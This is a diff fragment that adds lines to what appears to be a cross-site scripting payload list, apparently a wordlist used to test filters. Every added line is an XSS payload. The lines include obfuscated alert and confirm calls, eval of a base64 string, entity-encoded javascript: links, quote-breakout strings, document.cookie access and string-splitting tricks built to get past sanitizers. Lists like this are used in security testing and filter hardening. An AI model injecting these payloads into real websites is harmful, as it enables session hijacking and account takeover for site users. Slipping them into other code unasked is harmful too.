@@ -68,3 +68,16 @@ data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 <body background="javascript:alert(1)">
 <table background="javascript:alert(1)">
 <a href="  javascript:alert(1)">x</a>
+alert?.(document?.cookie)
+document["cookie"]
+eval(atob("YWxlcnQoMSk="))
+&gt; src onerror=confirm&lpar;1&rpar;&lt;
+<a href=javas&#99;ript:prompt(document.domain)>x</a>
+'-alert(1)//
+confirm.call(null,1)
+alert.apply(null, [1])
+(alert)(1)
+\"autof<x>ocus o<x>nfocus=alert<x>(1)//
+"));if(!self.x)self.x=!alert(document.domain)}catch(e){}//
+_c.constructor('alert(1)')()
+window['al'+'ert'](1)
